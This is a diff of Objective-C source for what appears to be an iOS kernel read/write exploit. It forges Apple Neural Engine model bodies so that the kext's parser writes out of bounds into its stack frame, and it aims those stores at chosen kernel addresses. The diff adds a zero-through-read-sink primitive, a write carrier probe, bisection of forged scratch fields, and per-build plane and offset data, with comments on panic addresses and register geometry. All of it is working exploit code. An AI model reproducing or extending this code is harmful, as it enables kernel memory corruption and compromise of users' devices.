+                                "confirmed before anything was built on it"];
+                }
+                _lastMaxOutcomeUnpinned = YES;
+                if (!_writeStoreConfirmed && !_inWriteVerification) {
+                    return [self fail:[NSString stringWithFormat:
+                        @"%@ the kext accepted the carrier and nothing has "
+                         "confirmed the store landed", op] code:97 error:error];
+                }
+                return YES;
+            }
+            ++unpinnedEmitted;
+            [self emit:[NSString stringWithFormat:
+                @"%@ UNPINNED OUTCOME the kext accepted the carrier instead of "
+                 "refusing it after the store (loaded=1 handle=%llu inputs=%u "
+                 "outputs=%u). That is not the signature this carrier shows on "
+                 "the devices it was built against, and this row has none of "
+                 "its own yet, so it is not treated as a failure. Whether the "
+                 "store landed is decided by reading the target back, not by "
+                 "this result",
+                op, result.programHandle, result.numInputs,
+                result.numOutputs]];
+            _lastMaxOutcomeUnpinned = YES;
+            if (!_writeStoreConfirmed && !_inWriteVerification) {
+                // Nothing has yet shown that a store actually lands on this
+                // kext, and every later write in a bring-up run is built on
+                // the ones before it: READ_SETUP forges a context out of them
+                // and then has the kernel walk it.  Carrying on from an
+                // unconfirmed store is how this row NULL-dereferenced the
+                // kernel at 0xfffffff00894fc2c (ldr x0,[x19,#0x2710] -> 0,
+                // then ldr w8,[x0,#0x48]) -- the context was never written.
+                // Stop here instead, and say what would settle it.
+                return [self fail:[NSString stringWithFormat:
+                    @"%@ the kext accepted the carrier and nothing has "
+                     "confirmed the store landed, so no further write was "
+                     "built on it. A run on an unvalidated row proves the "
+                     "store for itself before this point, so reaching here "
+                     "means that check was skipped: run it on its own with "
+                     "verifyWrites=YES in krw-bringup.plist", op]
+                                 code:97 error:error];
+            }
+            return YES;
+        }
         return [self fail:[NSString stringWithFormat:
             @"%@ did not reach the pinned post-store failure: loaded=%d handle=%llu error=%@",
             op, result.loaded, result.programHandle,
@@ -2374,6 +2786,56 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"H18_ZERO_REDIRECT READY procedure=%@ vector=%@ descriptor=%@",
         Hex64(procedure), Hex64(vector), Hex64(descriptor)]];
     return YES;
+}
+
+// A TRUE LOWERING, for a build whose native zero carrier loads and stores
+// nothing.  This is NOT a drop-in for zero64AtAddress and must never replace it:
+// zero64 is also issued as the transient clear of every composed write, and
+// routing those here would both recurse -- the read path forges its context with
+// ordinary writes -- and aim this carrier's collateral at the HOST_VM_INFO64
+// control record.  A device run on 2026-12-27 did exactly that, two
+// ZERO_VIA_SINK invocations against control+0 and control+8 during the write
+// verification's unfreeze, and the next HOST_VM_INFO64 prime returned
+// kr=0x0 count=0.  Only a REQUESTED zero, whose final value really must be
+// zero, comes here, and only inside the scratch window where the collateral is
+// ours to spend.
+- (BOOL)zero64ViaReadSinkAtAddress:(uint64_t)address error:(NSError **)error {
+    const uint32_t bias = _profile ? _profile->zeroViaReadSinkBias : 0;
+    if (bias == 0 || _readTemplate == nil || _zeroViaSinkTarget != 0) {
+        return [self fail:@"zero-via-sink is unavailable here"
+                         code:83 error:error];
+    }
+    if (![self validateAlignedWriteAddress:address error:error]) return NO;
+    // The collateral runs from T-bias to T+0x28, so demand that whole span sit
+    // inside the scratch window.  Outside it this carrier is not a zero, it is
+    // a 0xc8-byte scribble through someone else's data.
+    const uint64_t base = self.scratchAddress;
+    uint64_t spanEnd = 0;
+    if (base == 0 || address < base + bias ||
+        __builtin_add_overflow(address, 0x28ULL, &spanEnd) ||
+        spanEnd > base + _profile->scratchSize) {
+        return [self fail:[NSString stringWithFormat:
+            @"zero-via-sink refuses %@: [%@, %@) is not inside the scratch "
+            @"window, so its collateral is not ours to spend",
+            Hex64(address), Hex64(address - bias), Hex64(spanEnd)]
+                         code:83 error:error];
+    }
+    // One guard on the path to the store reads back `*(u64*)(sink+0x08)` and
+    // needs it nonzero.  That qword is not ours, so RAISE it: max never lowers,
+    // so a larger value survives and a zero or smaller one becomes the
+    // sentinel.  Either way the guard passes and nothing is lost.
+    if (![self write64MaxAtAddress:address - bias + 0x08
+                             value:kZeroProbeMagic error:error]) return NO;
+    // The two result-bearing guards read back the halves the carrier has just
+    // stored, so the value READ must have both halves nonzero.  Reading the
+    // target itself supplies them for every lowering this engine needs.
+    _zeroViaSinkTarget = address;
+    _sinkZeroIssued = YES;
+    uint64_t discarded = 0;
+    BOOL issued = [self bootstrapRead64AtAddress:address
+                                           value:&discarded error:error];
+    _zeroViaSinkTarget = 0;
+    return issued;
 }
 
 - (BOOL)zero64AtAddress:(uint64_t)address error:(NSError **)error {
@@ -2469,6 +2931,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->zeroMapCount == 1 && !result.exceptionRaised &&
         result.loaded && result.programHandle != 0 &&
         result.numInputs == 8 && result.numOutputs == 1 && !result.loadError;
+    if (!h12Completed && _profile->hwxCPUSubtype == 3 &&
+        _profile->zeroMapCount == 1) {
+        // An H12 profile whose zero carrier did not complete cannot rely on
+        // "the carrier returns only after both stores are visible", so the
+        // composed zero+max write may never become visible.
+        [self emitCarrierResult:result op:@"zero64" expected:@"loaded"];
+    }
     if (!h12Completed &&
         ![self expectedFailResult:result op:@"zero64" error:error]) return NO;
     if (loadResult) *loadResult = result;
@@ -2491,20 +2960,128 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                   loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
                        error:(NSError **)error {
     if (loadResult) *loadResult = nil;
+    /* Harvest runs exist to capture the ANE compiler's own native h12 output,
+     * which the clone route writes while the ZERO carrier loads. The max
+     * carrier is what panics an unproven row, and it is not needed for that,
+     * so stop here and let the run end without issuing it. */
+    if (_bringUpHarvest) {
+        /* Report into the probe log, not only the load journal: a harvest run
+         * is read from the probe log, and a run whose findings are invisible
+         * there is a run the user cannot act on. */
+        NSArray<NSString *> *products = [_transport cloneProductSummaries];
+        NSUInteger kept = 0, bodies = 0, native = 0;
+        for (NSString *product in products) {
+            [self emit:[@"BRINGUP HARVEST product " stringByAppendingString:
+                product]];
+            if ([product containsString:@" kept=1 "]) kept++;
+            if ([product containsString:@" hwx=yes"]) bodies++;
+            /* A body the device's own compiler produced for us, as opposed to
+             * the carrier we wrote into the package ourselves. */
+            if ([product hasPrefix:@"DIRECT_PRODUCT"] &&
+                [product containsString:@" hwx=yes"]) {
+                native++;
+            }
+        }
+        [self emit:[NSString stringWithFormat:
+            @"BRINGUP HARVEST zero carrier loaded; products=%lu hwx_bodies=%lu "
+             "kept=%lu native=%lu. The write carrier was deliberately not "
+             "issued, so this run cannot panic. Kept files are in "
+             "Documents/clone-products",
+            (unsigned long)products.count, (unsigned long)bodies,
+            (unsigned long)kept, (unsigned long)native]];
+        if (products.count == 0) {
+            [self emit:@"BRINGUP HARVEST the clone directory was empty or the "
+                        "clone route was not taken; check that this row is in "
+                        "KRWNeedsH12CloneTransport and that CLONE_COMPILE "
+                        "reported ok=1 in Documents/krw-load-journal.txt"];
+        } else if (native > 0) {
+            [self emit:@"BRINGUP HARVEST the device's own compiler produced a "
+                        "native h12 body; pull the DIRECT_PRODUCT path off the "
+                        "device and check it against the sha256 above. That "
+                        "body is a compile of the CLONE graph, so it is not yet "
+                        "a write carrier: a write carrier needs a write-graph "
+                        "MLIR fed through this same path"];
+            if (_profile->writeLowPlane == 0 ||
+                _profile->writeHighPlane == 0) {
+                // Harvest has nothing further to learn on a row like this, and
+                // repeating it cannot move the port forward.  Name the next
+                // run explicitly rather than leaving the operator to infer it.
+                [self emit:@"BRINGUP HARVEST this row has no pinned write plane "
+                            "pair, so harvesting again will report exactly "
+                            "this. The next run that can learn anything is the "
+                            "carrier loadability probe: REMOVE the harvest key "
+                            "from krw-bringup.plist, leaving enabled=YES as the "
+                            "only key in the file. That "
+                            "run issues the write carrier with this row's "
+                            "in-range read sink planes instead of the "
+                            "out-of-bounds pair, so it cannot write kernel "
+                            "memory, and it answers whether the carrier body "
+                            "survives this kext at all"];
+            }
+        } else if (kept == 0) {
+            [self emit:@"BRINGUP HARVEST neither the in-process compile nor the "
+                        "clone directory yielded an h12 body; check that "
+                        "DIRECT_COMPILE reported sym=1 and status=0"];
+        }
+        return [self fail:[NSString stringWithFormat:
+            @"harvest run complete: %lu product(s), %lu kept; the write "
+             "carrier was deliberately not issued",
+            (unsigned long)products.count, (unsigned long)kept]
+                         code:95 error:error];
+    }
     if (![self validateMaxWriteAddress:address error:error]) return NO;
-    if (_profile->writeLowPlane == 0 || _profile->writeHighPlane == 0) {
+    // Carrier loadability probe.  A bring-up plan may ask for the write
+    // carrier to be issued with the READ carrier's sink planes instead of the
+    // out-of-bounds pair.  That answers the one question a row with an
+    // unpinned plane pair cannot otherwise ask -- does this carrier BODY
+    // survive this kext's procedure-graph walk? -- without writing a single
+    // byte of kernel memory, because the sink pair is in range for the plane
+    // table and the parser therefore stores into its own PlanarMap slot
+    // instead of its caller's stack frame.  The sink pair is proven on this
+    // row: it is what the working read primitive already uses.  A probe run
+    // cannot produce a write and always ends in failure; what it yields is the
+    // kernel's own "Num root nodes" line per procedure in the syslog, plus
+    // the answer to whether the body loads at all.
+    const uint32_t probeLowPlane = _profile->readSinkLowPlane;
+    const uint32_t probeHighPlane = _profile->readSinkHighPlane;
+    const BOOL planeProbe =
+        _bringUpProbePlanes && probeLowPlane != 0 && probeHighPlane != 0;
+    if (!planeProbe &&
+        (_profile->writeLowPlane == 0 || _profile->writeHighPlane == 0)) {
         return [self fail:@"write carrier is not pinned for this build"
                          code:26 error:error];
     }
+    const uint32_t issuedLowPlane =
+        planeProbe ? probeLowPlane : _profile->writeLowPlane;
+    const uint32_t issuedHighPlane =
+        planeProbe ? probeHighPlane : _profile->writeHighPlane;
+    // A row whose carrier is not the stock write_max_template names its own
+    // field offsets; zero keeps write_max_template's.  The field *layout* is
+    // identical in every procedure of that carrier, so a single-procedure
+    // body only moves the base.
+    const NSUInteger lowPlaneOffset = _profile->writeLowPlaneOffset ?
+        _profile->writeLowPlaneOffset : 0x6600;
+    const NSUInteger addressLowOffset = _profile->writeAddressLowOffset ?
+        _profile->writeAddressLowOffset : 0x6638;
+    const NSUInteger highPlaneOffset = _profile->writeHighPlaneOffset ?
+        _profile->writeHighPlaneOffset : 0x6734;
+    const NSUInteger addressHighOffset = _profile->writeAddressHighOffset ?
+        _profile->writeAddressHighOffset : 0x676c;
+    const NSUInteger guardOffset = _profile->writeGuardOffset ?
+        _profile->writeGuardOffset : 0x512c;
+    const NSUInteger clearOffset = _profile->writeClearOffset ?
+        _profile->writeClearOffset : 0x5158;
+    const NSUInteger valueLowOffset = _profile->writeValueLowOffset ?
+        _profile->writeValueLowOffset : kMaxWriteValueLowOffsets[0];
     if (_writeTemplate.length != 81920 ||
-        Read32(_writeTemplate, 0x6600) != 0 ||
-        Read32(_writeTemplate, 0x6734) != 1 ||
-        Read32(_writeTemplate, 0x6638) != 0 ||
-        Read32(_writeTemplate, 0x676c) != 0 ||
-        Read32(_writeTemplate, kMaxWriteValueLowOffsets[0]) != 0 ||
-        Read32(_writeTemplate, kMaxWriteValueLowOffsets[0] + 8) != 0 ||
-        Read32(_writeTemplate, 0x512c) != 0x00010004 ||
-        Read64(_writeTemplate, 0x5158) != 0xf8) {
+        Read32(_writeTemplate, lowPlaneOffset) != 0 ||
+        Read32(_writeTemplate, highPlaneOffset) != 1 ||
+        Read32(_writeTemplate, addressLowOffset) != 0 ||
+        Read32(_writeTemplate, addressHighOffset) != 0 ||
+        Read32(_writeTemplate, valueLowOffset) != 0 ||
+        Read32(_writeTemplate, valueLowOffset + 8) != 0 ||
+        Read32(_writeTemplate, guardOffset) != 0x00010004 ||
+        Read64(_writeTemplate, clearOffset) != 0xf8) {
         return [self fail:@"write64_max template scalar mismatch" code:26 error:error];
     }
     if (_profile->zeroMapCount == 2) {
@@ -2529,10 +3106,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         _writeModelScratch = model;
     }
-    Write32(model, 0x6600, _profile->writeLowPlane);
-    Write32(model, 0x6638, (uint32_t)address);
-    Write32(model, 0x6734, _profile->writeHighPlane);
-    Write32(model, 0x676c, (uint32_t)(address >> 32));
+    Write32(model, lowPlaneOffset, issuedLowPlane);
+    Write32(model, addressLowOffset, (uint32_t)address);
+    Write32(model, highPlaneOffset, issuedHighPlane);
+    Write32(model, addressHighOffset, (uint32_t)(address >> 32));
     const NSUInteger valueCount =
         sizeof(kMaxWriteValueLowOffsets) /
             sizeof(kMaxWriteValueLowOffsets[0]);
@@ -2540,12 +3117,22 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _maxWriteValueSlotMask : 1;
     for (NSUInteger i = 0; i < valueCount; ++i) {
         if ((valueSlotMask & (1U << i)) == 0) continue;
-        const NSUInteger low = kMaxWriteValueLowOffsets[i];
+        const NSUInteger low = i == 0 ? valueLowOffset :
+            kMaxWriteValueLowOffsets[i];
         Write32(model, low, (uint32_t)value);
         Write32(model, low + 8, (uint32_t)(value >> 32));
     }
-    Write64(model, 0x5158, 0);
+    Write64(model, clearOffset, 0);
+    _lastMaxOutcomeUnpinned = NO;
     uint64_t operationStart = mach_absolute_time();
+    if (planeProbe) {
+        [self emit:[NSString stringWithFormat:
+            @"WRITE PROBE issuing %s with in-range sink planes %u/%u instead "
+             "of %u/%u: this tests whether the carrier body survives the "
+             "procedure-graph walk and CANNOT write kernel memory",
+            _profile->writeTemplate, issuedLowPlane, issuedHighPlane,
+            _profile->writeLowPlane, _profile->writeHighPlane]];
+    }
     if (!_suppressLogging) {
         [self emit:[NSString stringWithFormat:@"write64_max begin target=%@ value=%@",
             Hex64(address), Hex64(value)]];
@@ -2558,7 +3145,36 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *result = [_transport loadModelData:model
         tag:maxTag
         error:error];
-    if (!result) return [self fail:@"write64_max transport failure" code:27 error:error];
+    if (!result) {
+        if (planeProbe) {
+            return [self fail:@"write carrier probe: the transport refused the "
+                               "body, so it never reached the kext"
+                             code:96 error:error];
+        }
+        return [self fail:@"write64_max transport failure" code:27 error:error];
+    }
+    if (planeProbe) {
+        // Surviving this line is the whole result: the body reached the kext,
+        // was walked, and the device did not panic.  Nothing was written, so
+        // the run must not continue into code that assumes a live primitive.
+        // The device reaching this line at all is the result: the body was
+        // parsed and walked and the kernel is still up.  A rejected load is
+        // the DESIGNED outcome for a zeroMapCount == 1 row -- the carrier is
+        // meant to be refused after its store -- so loaded=0 here is a pass,
+        // not a failure, and only a panic would have been a negative answer.
+        [self emit:[NSString stringWithFormat:
+            @"WRITE PROBE no panic: the body was parsed and walked. "
+             "loaded=%d handle=%llu inputs=%lu outputs=%lu exception=%d (%@). "
+             "Check the syslog for this kext's own \"Num root nodes\" line, "
+             "logged once per procedure -- that count is the measurement",
+            result.loaded, (unsigned long long)result.programHandle,
+            (unsigned long)result.numInputs, (unsigned long)result.numOutputs,
+            result.exceptionRaised,
+            result.loaded ? @"loaded" : @"post-store reject, as designed"]];
+        return [self fail:@"write carrier probe complete: the body was issued "
+                           "with benign planes and no write was performed"
+                         code:96 error:error];
+    }
     BOOL h18Completed = _profile->zeroMapCount == 2 &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
         result.numInputs == 7 && result.numOutputs == 1;
@@ -2569,7 +3185,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         [self emit:[NSString stringWithFormat:
             @"write64_max issued target=%@ value=%@ transport=%@ elapsed_ms=%llu",
             Hex64(address), Hex64(value),
-            h18Completed ? @"loaded" : @"post-store-reject",
+            h18Completed ? @"loaded" :
+                (_lastMaxOutcomeUnpinned ? @"accepted-unpinned" :
+                                           @"post-store-reject"),
             ElapsedMilliseconds(operationStart)]];
     }
     return YES;
@@ -2866,8 +3484,53 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _exactScratchFieldLimit < count - startIndex) {
         endIndex = startIndex + _exactScratchFieldLimit;
     }
+    if (_bringUpActive && _bringUpConverged) {
+        // The search is over, so issue nothing: report the field and leave the
+        // plan file as it stands, since overwriting it would discard the very
+        // record that identified the field.
+        if (_bringUpHigh != 0 && _bringUpHigh <= count) {
+            NSUInteger suspect = _bringUpHigh - 1;
+            NSUInteger complete = suspect + 1;
+            NSString *phase = complete <= 4 ? @"root-context" :
+                complete <= 17 ? @"state-vector" :
+                complete <= 35 ? @"procedure-graph" :
+                complete <= 40 ? @"destination" : complete <= 44 ? @"metadata" :
+                complete <= 47 ? @"helper-records" : @"bind-and-log";
+            [self emit:[NSString stringWithFormat:
+                @"BRINGUP VERDICT field=%lu phase=%@ pointer=%@ offset=%@ "
+                 "value=%@ safe_fields=%lu total=%lu runs=%lu",
+                (unsigned long)suspect, phase, Hex64(writes[suspect].address),
+                Hex64(writes[suspect].address - base),
+                Hex64(writes[suspect].value), (unsigned long)_bringUpLow,
+                (unsigned long)count, (unsigned long)_bringUpRuns]];
+            return [self fail:[NSString stringWithFormat:
+                @"bring-up identified exact scratch field %lu (%@, value %@); "
+                 "no field was issued on this launch. Clear krw-bringup.plist "
+                 "to search again",
+                (unsigned long)suspect, phase, Hex64(writes[suspect].value)]
+                             code:94 error:error];
+        }
+        [self emit:[NSString stringWithFormat:
+            @"BRINGUP VERDICT none; all %lu fields completed without a panic, "
+             "so the fault is after the scratch is built",
+            (unsigned long)count]];
+        return [self fail:[NSString stringWithFormat:
+            @"bring-up completed all %lu exact scratch fields without a panic; "
+             "the fault is downstream of the forged scratch",
+            (unsigned long)count]
+                         code:94 error:error];
+    }
+    if (_bringUpActive) {
+        [self storeBringUpTrial:endIndex total:count outcome:@"attempting"];
+    }
     for (NSUInteger i = startIndex; i < endIndex; ++i) {
         uint64_t fieldStart = mach_absolute_time();
+        if (_bringUpActive) {
+            [self storeBringUpTrial:i + 1
+                              total:count
+                            outcome:@"attempting"
+                             cursor:@(i)];
+        }
         // The exact H12 scratch is loader-zeroed anonymous padding. Preserve
         // every required zero instead of invoking the successful native zero
         // graph, which later republishes parser residue. Values 1 and 10 are
@@ -2922,6 +3585,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             (unsigned long)startIndex, (unsigned long)endIndex,
             (unsigned long)(endIndex - startIndex), (unsigned long)count,
             ElapsedMilliseconds(scratchStart)]];
+        [self storeBringUpTrial:endIndex total:count outcome:@"survived"];
         return YES;
     }
     _exactScratchReady = YES;
@@ -2930,6 +3594,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         @"EXACT_SCRATCH READY context=%@ procedure=%@ writes=%lu end=%@ elapsed_ms=%llu",
         Hex64(context), Hex64(procedure), (unsigned long)count,
         Hex64(exactEnd), ElapsedMilliseconds(scratchStart)]];
+    [self storeBringUpTrial:count total:count outcome:@"survived"];
     return YES;
 }
 
@@ -2950,13 +3615,39 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:29 error:error];
     }
     const BOOL h12DirectZero = UsesH12NativeReadCarrier(_profile) && value == 0;
-    if (UsesComposedExactWrite(_profile) && !h12DirectZero) {
+    // A REQUESTED ZERO GOES THROUGH THE ZERO CARRIER, not the bounded direct
+    // graph, even on the H12 route.  The direct graph is a six-plane
+    // immediate-frame carrier (97/98/103/104/165/166) and on ANE 10.19.6 it
+    // does not store: a device run on 2026-12-27 issued it for a zero, the kext
+    // ACCEPTED the body outright (loaded=1 handle=3871 inputs=16 outputs=2
+    // error=none), and the read-back still returned the old value, so the
+    // clean-write restore failed with an exact qword verification mismatch --
+    // in a run that had already passed kreadbuf on kernel text and kwritebuf on
+    // a thirteen-byte span.  Its frame is a third one, distinct from the max
+    // store's and the read sink's, so aiming it would need its own derivation.
+    // There is no need: for value 0 the composed route IS the zero carrier --
+    // bootstrapWrite64AtAddress zeroes and returns before any max store -- and
+    // that carrier is proven to land on this row twice over.  The write
+    // verification's unfreeze zeroes the cache timestamp and the statistics
+    // come back live every time, and the composed route already issues it as
+    // the transient zero of EVERY non-zero exact write to these same addresses,
+    // whose results verified byte for byte.  A zero it could not deliver would
+    // have broken those too.
+    if (UsesComposedExactWrite(_profile)) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
-        BOOL issued = transientTargetZero ?
-            [self bootstrapWrite64AtAddress:address value:value error:error] :
-            [self write64MaxAtAddress:address value:value error:error];
+        BOOL issued;
+        if (value == 0 && _profile->zeroViaReadSinkBias != 0) {
+            // The ONLY call site of the lowering carrier: a requested zero,
+            // where zero is the final value and not a transient clear.
+            issued = [self zero64ViaReadSinkAtAddress:address error:error];
+        } else if (transientTargetZero) {
+            issued = [self bootstrapWrite64AtAddress:address value:value
+                                               error:error];
+        } else {
+            issued = [self write64MaxAtAddress:address value:value error:error];
+        }
         if (!issued) return NO;
         NSString *route = ComposedExactWriteRoute(_profile);
         // H18 loadModelData can return before the final mapped store is
@@ -2968,9 +3659,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 @"write64_exact settle_ms=1200 route=%@", route]];
         }
         [self emit:[NSString stringWithFormat:
-            @"write64_exact PASS target=%@ value=%@ route=%@ transient_target_zero=%d total_ms=%llu",
+            @"write64_exact PASS target=%@ value=%@ route=%@ transient_target_zero=%d zero_carrier_only=%d total_ms=%llu",
             Hex64(address), Hex64(value), route, transientTargetZero,
-            ElapsedMilliseconds(exactStart)]];
+            value == 0, ElapsedMilliseconds(exactStart)]];
         return YES;
     }
     if (!_exactScratchReady &&
@@ -3261,6 +3952,24 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:@"profile read post-object pair is outside the forged context"
                          code:31 error:error];
     }
+    // Fail closed rather than hand the kext a NULL.  Every 24A-era ANE kext
+    // dereferences the forged context's post-object link at +0x2710 -- 42 such
+    // loads in 24A446's ANE __TEXT_EXEC -- and 10.102.4 (24B156) dropped the
+    // field, with ZERO.  A row derived from a 24B156 layout therefore inherits
+    // a zero here, and the kext walks it: the 2026-12-27 panic on an
+    // iPhone12,3 at 0xfffffff00894fc2c, `ldr x0,[x19,#0x2710]` returning 0
+    // followed by `ldr w8,[x0,#0x48]`, reached only after the write store had
+    // been confirmed and both scratch graphs were READY.  There is no way to
+    // read the field's presence from inside the app before the first read
+    // works, so key it on the build and say what to set.
+    if (!hasPostObjectLink && _profile->build != NULL &&
+        strncmp(_profile->build, "24A", 3) == 0) {
+        return [self fail:@"this is a 24A-era build, whose ANE kext dereferences "
+                           "the forged read context at +0x2710; the row must set "
+                           "readPostObjectLinkOffset = 0x2710 or the first read "
+                           "panics the kernel on a NULL"
+                         code:31 error:error];
+    }
     if (__builtin_add_overflow(f, _profile->scratchSize, &scratchEnd) ||
         __builtin_add_overflow(f, 0x2758ULL, &readEnd) ||
         __builtin_add_overflow(f, 0x6faULL, &childEnd) ||
@@ -3441,19 +4150,47 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:33 error:error];
     }
     // Keep every store through the profiled result register inside the owned
-    // HOST_VM_INFO64 snapshot. 24B156 uses the enclosing frame's saved x27
-    // (planes 235/236), while
-    // 24A94425 writes its result object through saved x26 (planes 237/238).
-    // Both callers place the returned halves at +0x48/+0x90, and all six
-    // potentially touched qwords are captured below.
+    // HOST_VM_INFO64 snapshot.  WHICH saved register of the consumer's frame
+    // that is depends on the kext, exactly as it does for the max store:
+    //     10.102.4 (24B156)  saved x27  str w9,[x27,#0x48]  0xfffffff0089414dc
+    //     10.19.6  (24A446)  saved x26  str w9,[x26,#0x48]  0xfffffff00894fc78
+    // Of the four +0x48/+0x90 store pairs each kext carries, the two that
+    // belong to the read path are the two whose register differs.  24A94425
+    // also uses saved x26.
+    //
+    // THE PLANE IS NOT SEARCHED, IT IS COMPUTED.  The out-of-bounds store is
+    // `str w16,[x1]` with `x1 = x12 + sext(plane*4)` and `x12 = parser_sp +
+    // 0xfc`, byte-identical in both kexts, so a plane lands at
+    //     parser_sp + 0xfc + plane*4
+    // and the parser is called straight from the consumer, which fixes both
+    // save areas against parser_sp.  Against the consumer's save base
+    // C = parser_sp + 0x4a0 that is plane = C_offset/4 + 233, giving
+    //     x27 235/236   x26 237/238   x19 251/252
+    // and against the parser's own F = parser_sp + 0x250, plane = F_offset/4
+    // + 85, giving x25 91/92, x24 93/94, x19 103/104, x29 105/106.  Those
+    // reproduce every mapping already proven on hardware, from geometry alone.
+    //
+    // A ZERO IS ALSO ISSUED THROUGH THIS SINK on a build whose native zero
+    // carrier does not store.  The carrier's own `str xzr,[x26,#0xa0]` --
+    // already enumerated below as one of the six touched qwords -- is an exact
+    // eight-byte zero to a pointer this plane pair aims, so biasing the sink
+    // down by that offset clears the target instead of the relay.  No new
+    // plane, register or template is involved: it is the proven read carrier
+    // with a different aim.
     uint64_t forgedReadSink = relay;
+    if (_zeroViaSinkTarget != 0) {
+        if (_profile->zeroViaReadSinkBias == 0) {
+            return [self fail:@"zero-via-sink is not enabled for this profile"
+                             code:83 error:error];
+        }
+        forgedReadSink = _zeroViaSinkTarget - _profile->zeroViaReadSinkBias;
+    }
     uint32_t readSinkLowPlane = _profile->readSinkLowPlane;
     uint32_t readSinkHighPlane = _profile->readSinkHighPlane;
     uint32_t readContextLowPlane = 251;
     uint32_t readContextHighPlane = readContextLowPlane + 1;
     if (readSinkHighPlane != readSinkLowPlane + 1 ||
-        (h12NativeReadCarrier ? readSinkLowPlane != 235 :
-         (readSinkLowPlane != 235 && readSinkLowPlane != 237))) {
+        (readSinkLowPlane != 235 && readSinkLowPlane != 237)) {
         return [self fail:@"profile read sink planes are unsupported"
                          code:34 error:error];
     }
@@ -3461,9 +4198,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     NSMutableData *model = [_readTemplate mutableCopy];
     BOOL patched = NO;
     if (h12NativeReadCarrier) {
-        // The exact-build carrier must keep four m00 records adjacent. The
-        // profile match above also prevents the unsafe immediate-frame
-        // 87/88/103/104 diagnostic carrier from reaching the device.
+        // The exact-build carrier must keep four m00 records adjacent.  The
+        // body quartet check inside the patcher refuses a body carrying the
+        // immediate-frame 87/88/103/104 diagnostic quartet, and the sink-plane
+        // gate above keeps the profile to the two slots the frame geometry
+        // supports, so neither the body nor the aim can become one.
         patched = PatchH12NativeReadCarrier(
             _readTemplate, model, _profile, &_nativeReadLayout,
             forgedReadSink, self.scratchAddress);
@@ -3592,6 +4331,20 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         tag:[NSString stringWithFormat:@"read-%016llx", address]
         error:&transportError];
     uint64_t carrierMs = ElapsedMilliseconds(carrierStart);
+
+    if (_zeroViaSinkTarget != 0) {
+        // The relay was never aimed at, so there is nothing to copy out, to
+        // compare against a baseline, or to restore.  The carrier's refusal is
+        // the expected disposition here exactly as it is for a read.
+        [self emit:[NSString stringWithFormat:
+            @"ZERO_VIA_SINK issued target=%@ sink=%@ bias=0x%x loaded=%d "
+            @"error=%@ carrier_ms=%llu",
+            Hex64(_zeroViaSinkTarget), Hex64(forgedReadSink),
+            _profile->zeroViaReadSinkBias, result != nil,
+            transportError.localizedDescription ?: @"none", carrierMs]];
+        if (value) *value = 0;
+        return YES;
+    }
 
     kern_return_t copyoutReturn = KERN_FAILURE;
     mach_msg_type_number_t copyoutCount = 0;
@@ -3745,7 +4498,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // parser bookkeeping after loadModelData returns. Do not sample
             // the rearmed cache in that completion window.
             usleep(900 * 1000);
-            [self emit:@"KREAD REARM_SETTLE profile=iphone12,1-24B156 ms=900"];
+            [self emit:[NSString stringWithFormat:
+                @"KREAD REARM_SETTLE profile=%s ms=900",
+                _profile->identifier]];
         }
         NSData *relayRearmed = resetCurrent && resetLast ?
             HostVMInfo64Copy(1, &hostReturn, &hostCount) : nil;
@@ -6092,6 +6847,31 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // caller's bytes. Eight-byte stores cannot cross a 16 KiB page boundary.
     uint64_t shadowStart = address & ~7ULL;
     uint64_t shadowLast = last & ~7ULL;
+    // A LOWERING THROUGH THE READ SINK CLOBBERS ONE QWORD ABOVE ITS TARGET.
+    // Disassembling the carrier's own function end to end, every store through
+    // the forged sink P is P+0 (str x8), P+0x48 (str w9), P+0x90/P+0x94
+    // (str w9 / str w8), P+0xa0 (str xzr -- the zero) and P+0xa8/P+0xac
+    // (str w0 / str w9).  Against T = P+0xa0 that is T-0xa0, T-0x58, T-0x10 and
+    // exactly ONE slot above: T+0x08, which takes w0:w9.  A device run on
+    // 2026-12-27 showed it as 0x000000e800000004 landing on the proof
+    // envelope's third qword, which the proof reads but does not write.
+    // So reserve a trailing guard qword, snapshot it with the rest, and write
+    // it back after the ascending pass.  Writing ascending already repairs
+    // every clobber inside the envelope -- zeroing qword i dirties i+1, which
+    // is written next -- and the guard absorbs the one that escapes the top.
+    const BOOL lowersThroughReadSink = UsesComposedExactWrite(_profile) &&
+        _profile->zeroViaReadSinkBias != 0;
+    _sinkZeroIssued = NO;
+    uint64_t guardWord = 0;
+    if (lowersThroughReadSink &&
+        !__builtin_add_overflow(shadowLast, 8ULL, &guardWord) &&
+        (guardWord & ~0x3fffULL) == (shadowLast & ~0x3fffULL)) {
+        // Only when it stays on the same 16 KiB page: an eight-byte store
+        // cannot cross one, so a guard beyond it is not ours to read or write.
+        shadowLast = guardWord;
+    } else {
+        guardWord = 0;
+    }
     uint64_t wordCount64 = ((shadowLast - shadowStart) >> 3) + 1;
     if (wordCount64 > NSUIntegerMax / sizeof(uint64_t)) {
         return [self fail:@"clean write shadow is too large" code:73 error:error];
@@ -6208,6 +6988,29 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             rollbackError ? [NSString stringWithFormat:@" (%@)",
                 rollbackError.localizedDescription] : @""]
                          code:75 error:error];
+    }
+    // Only a lowering clobbers it.  A pass made entirely of raises leaves the
+    // guard alone, so an ordinary write stays blast-free.
